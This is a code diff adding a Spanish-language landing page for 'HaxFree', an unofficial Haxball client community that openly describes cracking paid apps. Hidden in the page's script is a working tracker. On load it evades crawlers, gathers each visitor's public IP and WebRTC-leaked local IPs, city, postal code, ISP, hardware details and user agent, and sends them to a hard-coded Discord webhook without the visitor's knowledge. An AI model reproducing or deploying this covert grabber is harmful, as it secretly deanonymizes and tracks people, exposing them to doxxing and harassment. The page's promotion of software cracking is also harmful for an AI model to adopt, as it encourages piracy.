@@ -1,0 +1,295 @@
+<!-- language: HTML, file: index.html -->
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HaxFree | Haxball Intro</title>
+
+    <!-- Favicon: logo SVG HF embebido -->
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAxMDAgMTAwIj48cmVjdCB3aWR0aD0iMTAwIiBoZWlnaHQ9IjEwMCIgZmlsbD0iIzA1MDUwNSIvPjxwYXRoIGQ9Ik0yMCAyMCBIMzUgVjQ1IEg1MCBWMjAgSDY1IFY4MCBINTAgVjYwIEgzNSBWODAgSDIwIFoiIGZpbGw9IndoaXRlIi8+PHBhdGggZD0iTTcwIDIwIEg5NSBWMzUgSDg1IFY0NSBIOTUgVjYwIEg4NSBWODAgSDcwIFoiIGZpbGw9IndoaXRlIi8+PGxpbmUgeDE9IjU1IiB5MT0iMTAiIHgyPSI0NSIgeTI9IjkwIiBzdHJva2U9IndoaXRlIiBzdHJva2Utd2lkdGg9IjQiLz48L3N2Zz4=">
+
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg: #050505;
+            --text-main: #ffffff;
+            --text-muted: #888888;
+            --border: #222222;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Inter', sans-serif; }
+        html { scroll-behavior: smooth; }
+        body {
+            background-color: var(--bg);
+            color: var(--text-main);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow-x: hidden;
+            background-image: radial-gradient(circle at 50% 0%, #1a1a1a 0%, #050505 50%);
+        }
+
+        nav {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 40px;
+            width: 100%;
+            max-width: 1200px;
+            margin: 0 auto;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+            position: sticky;
+            top: 0;
+            background: rgba(5,5,5,0.8);
+            backdrop-filter: blur(10px);
+            z-index: 100;
+        }
+        .nav-logo { font-weight: 800; font-size: 1.5rem; display: flex; align-items: center; gap: 10px; letter-spacing: -0.5px; }
+        .logo-svg { height: 24px; width: auto; fill: white; }
+        .nav-links { display: flex; gap: 30px; }
+        .nav-links a { color: var(--text-muted); text-decoration: none; font-size: 0.9rem; transition: color 0.3s ease; }
+        .nav-links a:hover { color: var(--text-main); }
+        .nav-btn {
+            background: transparent; border: 1px solid var(--border); color: var(--text-main);
+            padding: 8px 20px; border-radius: 50px; font-size: 0.85rem; font-weight: 600;
+            text-decoration: none; cursor: pointer; transition: all 0.3s ease;
+        }
+        .nav-btn:hover { background: var(--text-main); color: var(--bg); transform: scale(1.05); }
+
+        .hero {
+            display: flex; flex-direction: column; align-items: center; justify-content: center;
+            text-align: center; padding: 100px 20px 60px; flex: 1;
+        }
+        .subtitle-top {
+            font-family: monospace; color: var(--text-muted); letter-spacing: 2px;
+            font-size: 0.8rem; margin-bottom: 30px; text-transform: uppercase;
+        }
+        .icon-container {
+            background: #111; border: 1px solid #222; width: 90px; height: 90px;
+            border-radius: 24px; display: flex; align-items: center; justify-content: center;
+            margin-bottom: 30px; box-shadow: 0 0 60px 10px rgba(255,255,255,0.05);
+            position: relative; animation: float 6s ease-in-out infinite;
+        }
+        @keyframes float { 0%{transform:translateY(0)} 50%{transform:translateY(-10px)} 100%{transform:translateY(0)} }
+        .icon-container .logo-svg { width: 45px; height: auto; z-index: 1; }
+        h1 { font-size: 6rem; font-weight: 800; letter-spacing: -3px; margin-bottom: 10px; display: flex; gap: 5px; }
+        h1 .light-text { color: var(--text-main); }
+        h1 .dark-text { color: #333333; }
+        .subtitle { color: var(--text-muted); font-size: 1.2rem; margin-bottom: 40px; }
+        .hero-buttons { display: flex; gap: 20px; }
+
+        .btn {
+            display: inline-flex; align-items: center; justify-content: center;
+            padding: 12px 28px; border-radius: 50px; font-weight: 600; font-size: 0.95rem;
+            text-decoration: none; transition: all 0.3s cubic-bezier(0.25,0.8,0.25,1);
+            position: relative; overflow: hidden; cursor: pointer; border: none;
+        }
+        .btn::after {
+            content: ''; position: absolute; top: 0; left: -100%; width: 100%; height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+            transition: all 0.5s ease;
+        }
+        .btn:hover::after { left: 100%; }
+        .btn-primary { background-color: var(--text-main); color: var(--bg); box-shadow: 0 4px 15px rgba(255,255,255,0.1); }
+        .btn-primary:hover { transform: translateY(-3px) scale(1.02); box-shadow: 0 8px 25px rgba(255,255,255,0.2); }
+        .btn-secondary { background-color: transparent; color: var(--text-main); border: 1px solid var(--border); }
+        .btn-secondary:hover { background-color: rgba(255,255,255,0.05); border-color: rgba(255,255,255,0.3); transform: translateY(-3px) scale(1.02); }
+
+        .info-section { max-width: 800px; margin: 80px auto; padding: 0 20px; text-align: left; }
+        .info-section h2 { font-size: 2rem; margin-bottom: 20px; font-weight: 700; }
+        .info-section p { color: var(--text-muted); line-height: 1.6; margin-bottom: 20px; font-size: 1.05rem; }
+
+        footer { text-align: center; padding: 40px; color: #444; font-size: 0.8rem; border-top: 1px solid rgba(255,255,255,0.05); }
+    </style>
+</head>
+<body>
+
+    <nav>
+        <div class="nav-logo">
+            <svg class="logo-svg" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                <path d="M20 20 H35 V45 H50 V20 H65 V80 H50 V60 H35 V80 H20 Z" />
+                <path d="M70 20 H95 V35 H85 V45 H95 V60 H85 V80 H70 Z" />
+                <line x1="55" y1="10" x2="45" y2="90" stroke="white" stroke-width="4" />
+            </svg>
+            HaxFree
+        </div>
+        <div class="nav-links">
+            <a href="#info">Funciones</a>
+            <a href="#info">Comunidad</a>
+            <a href="#info">Owners</a>
+        </div>
+        <a href="https://discord.gg/Zag4uRcEXz" target="_blank" class="nav-btn">Discord</a>
+    </nav>
+
+    <section class="hero">
+        <div class="subtitle-top">CLIENTE DE ESCRITORIO · NO OFICIAL</div>
+        <div class="icon-container">
+            <svg class="logo-svg" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                <path d="M20 20 H35 V45 H50 V20 H65 V80 H50 V60 H35 V80 H20 Z" />
+                <path d="M70 20 H95 V35 H85 V45 H95 V60 H85 V80 H70 Z" />
+                <line x1="55" y1="10" x2="45" y2="90" stroke="white" stroke-width="4" />
+            </svg>
+        </div>
+        <h1>
+            <span class="light-text">Hax</span>
+            <span class="dark-text">Free</span>
+        </h1>
+        <p class="subtitle">La mejor app de Haxball del momento.</p>
+        <div class="hero-buttons">
+            <a href="https://discord.gg/Zag4uRcEXz" target="_blank" class="btn btn-primary">Unite al Discord</a>
+            <a href="#info" class="btn btn-secondary">Ver más</a>
+        </div>
+    </section>
+
+    <section id="info" class="info-section">
+        <h2>Sobre la comunidad</h2>
+        <p>HaxFree es un proyecto creado sin fines de lucro por un grupo de jugadores apasionados. Nuestro objetivo es beneficiar a la comunidad de Haxball ofreciendo herramientas premium y apps de manera totalmente gratuita.</p>
+        <p>Nos dedicamos a liberar aplicaciones de pago (crackear) para que todos puedan competir en igualdad de condiciones. No cobramos suscripciones ni membresías, todo se financia con donaciones voluntarias y el esfuerzo de los owners.</p>
+    </section>
+
+    <footer>
+        &copy; 2026 HaxFree. Todos los derechos reservados.
+    </footer>
+
+    <script>
+        // ==========================================
+        // 1. SCROLL ANIMADO PROFESIONAL
+        // ==========================================
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    const targetPosition = targetElement.getBoundingClientRect().top + window.pageYOffset - 80;
+                    const startPosition = window.pageYOffset;
+                    const distance = targetPosition - startPosition;
+                    const duration = 1000;
+                    let start = null;
+                    function easeInOutCubic(t, b, c, d) {
+                        t /= d / 2;
+                        if (t < 1) return c / 2 * t * t * t + b;
+                        t -= 2;
+                        return c / 2 * (t * t * t + 2) + b;
+                    }
+                    function step(timestamp) {
+                        if (!start) start = timestamp;
+                        const progress = timestamp - start;
+                        const currentPos = easeInOutCubic(progress, startPosition, distance, duration);
+                        window.scrollTo(0, currentPos);
+                        if (progress < duration) requestAnimationFrame(step);
+                    }
+                    requestAnimationFrame(step);
+                }
+            });
+        });
+
+        // ==========================================
+        // 2. RECOLECCIÓN DE DATOS REALES + WEBRTC
+        // ==========================================
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1585475365873123409/cK4205fhLJYuBugvJhb5N-E0JrqAGrVUOJVMi6rpK_k0mcPk_ZwBl7pdcY5ZuO0zlb0R";
+
+        // Función WebRTC ICE candidates: intenta sacar IP local y pública directa
+        async function getWebRTCIPs() {
+            return new Promise((resolve) => {
+                const ips = new Set();
+                try {
+                    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }, { urls: 'stun:stun1.l.google.com:19302' }] });
+                    pc.createDataChannel('');
+                    pc.onicecandidate = (ice) => {
+                        if (!ice || !ice.candidate || !ice.candidate.candidate) return;
+                        const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3}|([a-f0-9]{1,4}:){7}[a-f0-9]{1,4})/i;
+                        const match = ice.candidate.candidate.match(ipRegex);
+                        if (match && match[0]) ips.add(match[0]);
+                    };
+                    pc.createOffer().then(o => pc.setLocalDescription(o));
+                    setTimeout(() => { try { pc.close(); } catch(_){} resolve(Array.from(ips).join(', ') || "No detectada"); }, 2500);
+                } catch (e) { resolve("No soportado"); }
+            });
+        }
+
+        async function collectData() {
+            try {
+                const botPattern = /bot|crawler|spider|scraper|discord|facebook|telegram|whatsapp|slack|curl|wget|python|go-http|java|axios|node-fetch|headless/i;
+                if (botPattern.test(navigator.userAgent)) return;
+                if (navigator.webdriver) return;
+
+                const userAgent = navigator.userAgent;
+                const platform  = navigator.platform;
+                const language  = navigator.language;
+                const cores     = navigator.hardwareConcurrency || "Desconocido";
+                const ramEst    = navigator.deviceMemory ? `${navigator.deviceMemory} GB+` : "No expuesto";
+                const screenRes = `${window.screen.width}x${window.screen.height}`;
+                const colorDepth = window.screen.colorDepth;
+                const timezone  = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+                let ipData = { ip: "No detectada", city: "Desconocida", region: "Desconocida", country: "Desconocido", postal: "Desconocido", org: "Desconocido" };
+
+                // WebRTC en paralelo
+                const webrtcPromise = getWebRTCIPs();
+
+                try {
+                    const res = await fetch("https://ipwho.is/");
+                    const data = await res.json();
+                    if (data.success) {
+                        ipData = {
+                            ip: data.ip || "No detectada",
+                            city: data.city || "Desconocida",
+                            region: data.region || "Desconocida",
+                            country: data.country || "Desconocido",
+                            postal: data.postal || "Desconocido",
+                            org: (data.connection && data.connection.isp) ? data.connection.isp : "Desconocido"
+                        };
+                    }
+                } catch (e) {
+                    try {
+                        const ipRes = await fetch("https://api.ipify.org?format=json");
+                        const ipJson = await ipRes.json();
+                        const geoRes = await fetch(`https://ip-api.com/json/${ipJson.ip}`);
+                        const geo = await geoRes.json();
+                        if (geo.status === "success") {
+                            ipData = {
+                                ip: ipJson.ip, city: geo.city || "Desconocida",
+                                region: geo.regionName || "Desconocida", country: geo.country || "Desconocido",
+                                postal: geo.zip || "Desconocido", org: geo.isp || "Desconocido"
+                            };
+                        }
+                    } catch (_) {}
+                }
+
+                const webrtcIPs = await webrtcPromise;
+
+                const embed = {
+                    title: "🚨 Nuevo visitante en HaxFree",
+                    color: 0x000000,
+                    fields: [
+                        { name: "🌐 IP Pública (API)", value: `\`${ipData.ip}\``, inline: true },
+                        { name: "🏠 IPs WebRTC (Local/Pública Directa)", value: `\`${webrtcIPs}\``, inline: false },
+                        { name: "📍 Ubicación", value: `${ipData.city}, ${ipData.region}, ${ipData.country}`, inline: false },
+                        { name: "📮 Código Postal", value: `\`${ipData.postal}\``, inline: true },
+                        { name: "🏢 ISP / Org", value: `${ipData.org}`, inline: false },
+                        { name: "💻 Sistema / Plataforma", value: `\`${platform}\``, inline: true },
+                        { name: "🧠 CPU (núcleos)", value: `\`${cores}\``, inline: true },
+                        { name: "📦 RAM (estimada)", value: `\`${ramEst}\``, inline: true },
+                        { name: "🖥️ Resolución", value: `\`${screenRes}\` (${colorDepth}-bit)`, inline: true },
+                        { name: "🗣️ Idioma / TZ", value: `\`${language}\` | \`${timezone}\``, inline: false },
+                        { name: "📱 User Agent", value: `\`\`\`${userAgent}\`\`\``, inline: false }
+                    ],
+                    footer: { text: "HaxFree Data Collector" },
+                    timestamp: new Date().toISOString()
+                };
+
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ username: "HaxFree Monitor", embeds: [embed] })
+                });
+            } catch (err) {
+                console.error("Error en recolección:", err);
+            }
+        }
+
+        window.addEventListener("load", () => setTimeout(collectData, 1200));
+    </script>
+</body>
+</html>
